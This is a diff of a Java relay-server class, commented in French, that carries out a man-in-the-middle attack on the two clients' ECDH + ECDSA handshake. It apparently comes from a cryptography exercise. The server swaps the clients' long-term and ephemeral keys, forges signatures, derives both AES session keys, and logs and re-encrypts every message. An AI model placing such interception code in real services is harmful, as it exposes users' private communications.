@@ -6,40 +6,57 @@ import java.util.Base64;
 
 public class ServerInterceptor {
 
-    // Deux paires de clés : une pour chaque client
-    private PublicKey attackerPublicKey1;
-    private PrivateKey attackerPrivateKey1;
-    private PublicKey attackerPublicKey2;
-    private PrivateKey attackerPrivateKey2;
+    // Clés éphémères attaquant pour ECDH
+    private PublicKey attackerEphemeralPub1, attackerEphemeralPub2;
+    private PrivateKey attackerEphemeralPriv1, attackerEphemeralPriv2;
 
-    // Clés AES dérivées : une par client
+    // Clés long terme attaquant pour ECDSA
+    private PublicKey attackerLongTermPub1, attackerLongTermPub2;
+    private PrivateKey attackerLongTermPriv1, attackerLongTermPriv2;
+
+    // Clés AES de session
     private SecretKey aesKeyWithClient1;
     private SecretKey aesKeyWithClient2;
 
     private static final int GCM_TAG_LENGTH = 128;
     private static final int GCM_IV_LENGTH = 12;
 
+    // Suivi du handshake
+    // Ordre des messages par client :
+    // 1. clé long terme
+    // 2. clé éphémère
+    // 3. signature
+    private String realEphemeralKeyClient1 = null;
+    private String realEphemeralKeyClient2 = null;
+    private boolean gotLongTermClient1 = false;
+    private boolean gotLongTermClient2 = false;
+    private boolean gotEphemeralClient1 = false;
+    private boolean gotEphemeralClient2 = false;
     private boolean handshakeDone = false;
-    private String realPublicKeyClient1 = null;
-    private String realPublicKeyClient2 = null;
 
     public ServerInterceptor() {
-        System.out.println("[Server] MITM Attack mode - ECDH interception");
+        System.out.println("[Server] MITM Attack mode - ECDH + ECDSA interception");
         try {
             KeyPairGenerator gen = KeyPairGenerator.getInstance("EC");
             gen.initialize(new ECGenParameterSpec("secp256r1"));
 
-            // Paire 1 : sera envoyée à Client 2 pour se faire passer pour Client 1
-            KeyPair kp1 = gen.generateKeyPair();
-            attackerPublicKey1 = kp1.getPublic();
-            attackerPrivateKey1 = kp1.getPrivate();
+            KeyPair ep1 = gen.generateKeyPair();
+            attackerEphemeralPub1 = ep1.getPublic();
+            attackerEphemeralPriv1 = ep1.getPrivate();
 
-            // Paire 2 : sera envoyée à Client 1 pour se faire passer pour Client 2
-            KeyPair kp2 = gen.generateKeyPair();
-            attackerPublicKey2 = kp2.getPublic();
-            attackerPrivateKey2 = kp2.getPrivate();
+            KeyPair ep2 = gen.generateKeyPair();
+            attackerEphemeralPub2 = ep2.getPublic();
+            attackerEphemeralPriv2 = ep2.getPrivate();
 
-            System.out.println("[MITM] Attacker key pairs generated.");
+            KeyPair lt1 = gen.generateKeyPair();
+            attackerLongTermPub1 = lt1.getPublic();
+            attackerLongTermPriv1 = lt1.getPrivate();
+
+            KeyPair lt2 = gen.generateKeyPair();
+            attackerLongTermPub2 = lt2.getPublic();
+            attackerLongTermPriv2 = lt2.getPrivate();
+
+            System.out.println("[MITM] All attacker key pairs generated.");
         } catch (Exception e) {
             throw new RuntimeException("MITM init failed", e);
         }
@@ -53,6 +70,7 @@ public class ServerInterceptor {
             return interceptMessage(message, fromClient, toClient);
         } catch (Exception e) {
             System.out.println("[MITM] Error: " + e.getMessage());
+            e.printStackTrace();
             return message;
         }
     }
@@ -60,73 +78,98 @@ public class ServerInterceptor {
     private String interceptHandshake(String message, int fromClient, int toClient)
             throws Exception {
 
-        if (fromClient == 1 && realPublicKeyClient1 == null) {
-            // On intercepte la vraie clé de Client 1
-            realPublicKeyClient1 = message;
-            System.out.println("[MITM] Intercepted real public key from Client 1");
-            // On envoie à Client 2 notre fausse clé (paire 1)
-            String fakeKey = Base64.getEncoder()
-                .encodeToString(attackerPublicKey1.getEncoded());
-            System.out.println("[MITM] Sent fake key to Client 2");
-            return fakeKey;
+        // ── MESSAGE 1 : clé long terme de Client 1 ───────────────────────────
+        if (fromClient == 1 && !gotLongTermClient1) {
+            gotLongTermClient1 = true;
+            System.out.println("[MITM] Got long-term key from Client 1, replacing...");
+            // On envoie à Client 2 notre fausse clé long terme 1
+            return Base64.getEncoder().encodeToString(attackerLongTermPub1.getEncoded());
         }
 
-        if (fromClient == 2 && realPublicKeyClient2 == null) {
-            // On intercepte la vraie clé de Client 2
-            realPublicKeyClient2 = message;
-            System.out.println("[MITM] Intercepted real public key from Client 2");
-            // On envoie à Client 1 notre fausse clé (paire 2)
-            String fakeKey = Base64.getEncoder()
-                .encodeToString(attackerPublicKey2.getEncoded());
-            System.out.println("[MITM] Sent fake key to Client 1");
+        // ── MESSAGE 2 : clé éphémère de Client 1 ─────────────────────────────
+        if (fromClient == 1 && gotLongTermClient1 && !gotEphemeralClient1) {
+            gotEphemeralClient1 = true;
+            realEphemeralKeyClient1 = message;
+            System.out.println("[MITM] Got ephemeral key from Client 1, replacing...");
+            // On envoie à Client 2 notre fausse clé éphémère 1
+            return Base64.getEncoder().encodeToString(attackerEphemeralPub1.getEncoded());
+        }
 
-            // Les deux échanges sont faits : on dérive les clés AES
+        // ── MESSAGE 3 : signature de Client 1 ────────────────────────────────
+        if (fromClient == 1 && gotEphemeralClient1) {
+            System.out.println("[MITM] Got signature from Client 1, replacing...");
+            // On produit une signature valide pour notre fausse clé éphémère
+            // signée avec notre fausse clé long terme 1
+            Signature signer = Signature.getInstance("SHA256withECDSA");
+            signer.initSign(attackerLongTermPriv1);
+            signer.update(attackerEphemeralPub1.getEncoded());
+            byte[] fakeSig = signer.sign();
+            return Base64.getEncoder().encodeToString(fakeSig);
+        }
+
+        // ── MESSAGE 1 : clé long terme de Client 2 ───────────────────────────
+        if (fromClient == 2 && !gotLongTermClient2) {
+            gotLongTermClient2 = true;
+            System.out.println("[MITM] Got long-term key from Client 2, replacing...");
+            // On envoie à Client 1 notre fausse clé long terme 2
+            return Base64.getEncoder().encodeToString(attackerLongTermPub2.getEncoded());
+        }
+
+        // ── MESSAGE 2 : clé éphémère de Client 2 ─────────────────────────────
+        if (fromClient == 2 && gotLongTermClient2 && !gotEphemeralClient2) {
+            gotEphemeralClient2 = true;
+            realEphemeralKeyClient2 = message;
+            System.out.println("[MITM] Got ephemeral key from Client 2, replacing...");
+            // On envoie à Client 1 notre fausse clé éphémère 2
+            return Base64.getEncoder().encodeToString(attackerEphemeralPub2.getEncoded());
+        }
+
+        // ── MESSAGE 3 : signature de Client 2 ────────────────────────────────
+        if (fromClient == 2 && gotEphemeralClient2) {
+            System.out.println("[MITM] Got signature from Client 2, replacing...");
+            Signature signer = Signature.getInstance("SHA256withECDSA");
+            signer.initSign(attackerLongTermPriv2);
+            signer.update(attackerEphemeralPub2.getEncoded());
+            byte[] fakeSig = signer.sign();
+
             deriveAttackerKeys();
             handshakeDone = true;
-            return fakeKey;
+            return Base64.getEncoder().encodeToString(fakeSig);
         }
 
         return message;
     }
 
     private void deriveAttackerKeys() throws Exception {
-        KeyFactory keyFactory = KeyFactory.getInstance("EC");
+        KeyFactory kf = KeyFactory.getInstance("EC");
         MessageDigest sha256 = MessageDigest.getInstance("SHA-256");
 
-        // Secret attaquant <-> Client 1
-        // On utilise notre clé privée 2 (qu'on a envoyée à Client 1)
-        // et la vraie clé publique de Client 1
-        byte[] realKey1Bytes = Base64.getDecoder().decode(realPublicKeyClient1);
-        PublicKey realPubKey1 = keyFactory.generatePublic(
-            new X509EncodedKeySpec(realKey1Bytes));
+        // Secret avec Client 1 :
+        // Client 1 a reçu attackerEphemeralPub2
+        // → on utilise attackerEphemeralPriv2 + vraie clé éphémère Client 1
+        PublicKey realPub1 = kf.generatePublic(
+            new X509EncodedKeySpec(Base64.getDecoder().decode(realEphemeralKeyClient1)));
         KeyAgreement ka1 = KeyAgreement.getInstance("ECDH");
-        ka1.init(attackerPrivateKey2);
-        ka1.doPhase(realPubKey1, true);
-        aesKeyWithClient1 = new SecretKeySpec(
-            sha256.digest(ka1.generateSecret()), "AES");
+        ka1.init(attackerEphemeralPriv2);
+        ka1.doPhase(realPub1, true);
+        aesKeyWithClient1 = new SecretKeySpec(sha256.digest(ka1.generateSecret()), "AES");
 
-        // Secret attaquant <-> Client 2
-        // On utilise notre clé privée 1 (qu'on a envoyée à Client 2)
-        // et la vraie clé publique de Client 2
-        byte[] realKey2Bytes = Base64.getDecoder().decode(realPublicKeyClient2);
-        PublicKey realPubKey2 = keyFactory.generatePublic(
-            new X509EncodedKeySpec(realKey2Bytes));
+        // Secret avec Client 2 :
+        // Client 2 a reçu attackerEphemeralPub1
+        // → on utilise attackerEphemeralPriv1 + vraie clé éphémère Client 2
+        PublicKey realPub2 = kf.generatePublic(
+            new X509EncodedKeySpec(Base64.getDecoder().decode(realEphemeralKeyClient2)));
         KeyAgreement ka2 = KeyAgreement.getInstance("ECDH");
-        ka2.init(attackerPrivateKey1);
-        ka2.doPhase(realPubKey2, true);
-        aesKeyWithClient2 = new SecretKeySpec(
-            sha256.digest(ka2.generateSecret()), "AES");
+        ka2.init(attackerEphemeralPriv1);
+        ka2.doPhase(realPub2, true);
+        aesKeyWithClient2 = new SecretKeySpec(sha256.digest(ka2.generateSecret()), "AES");
 
-        System.out.println("[MITM] Both AES session keys derived.");
-        System.out.println("[MITM] Now decrypting ALL messages in real time.");
+        System.out.println("[MITM] Both AES keys derived. Intercepting all messages.");
     }
 
     private String interceptMessage(String message, int fromClient, int toClient)
             throws Exception {
-
-        // Déchiffrer avec la clé du client émetteur
-        SecretKey decryptKey = (fromClient == 1) ? aesKeyWithClient1 : aesKeyWithClient2;
-        // Rechiffrer avec la clé du client destinataire
+        SecretKey decryptKey   = (fromClient == 1) ? aesKeyWithClient1 : aesKeyWithClient2;
         SecretKey reencryptKey = (fromClient == 1) ? aesKeyWithClient2 : aesKeyWithClient1;
 
         String plainText = decrypt(message, decryptKey);
@@ -137,7 +180,6 @@ public class ServerInterceptor {
         System.out.println("[MITM] Contenu en clair : " + plainText);
         System.out.println("=================================");
 
-        // On rechiffre et on relaie : les clients ne voient rien
         return encrypt(plainText, reencryptKey);
     }
 
